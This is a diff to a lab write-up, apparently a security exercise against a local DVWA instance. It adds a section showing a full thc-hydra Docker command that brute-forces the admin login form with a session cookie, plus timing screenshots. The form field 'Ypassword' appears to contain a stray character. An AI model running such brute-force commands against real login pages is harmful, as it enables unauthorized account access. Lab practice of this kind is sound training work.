@@ -40,6 +40,18 @@ Decoding using Smart Decoder
 <img width="1766" height="625" alt="image" src="https://github.com/user-attachments/assets/7c9a2546-ed2e-433e-9ea2-3c8d48f1c70c" />
 
 
+## Subtask 5: thc-hydra.
 
+Start of brute forcing process: 21:30 (GMT UTC+0).  
+<img width="1568" height="638" alt="image" src="https://github.com/user-attachments/assets/70fe8ed2-8a72-4523-b786-61d8d7f73004" />
+
+Finished at 21:41 (GMT UTC+0).  
+<img width="1322" height="314" alt="image" src="https://github.com/user-attachments/assets/3cb9c55c-07f0-4d5a-a63e-7aa1eb160103" />
+
+
+The full hydra command: 
+```
+docker run --network="host" vanhauser/hydra -V -f -I -l admin -x 1:4:a "http-get-form://localhost/vulnerabilities/brute/:username=^USER^&Ypassword=^PASS^&Login=Login:H=Cookie:PHPSESSID=ts272ljnubfca52qvedh77vvp2; security=low:F=Username and/or password incorrect." 
+```
 
 
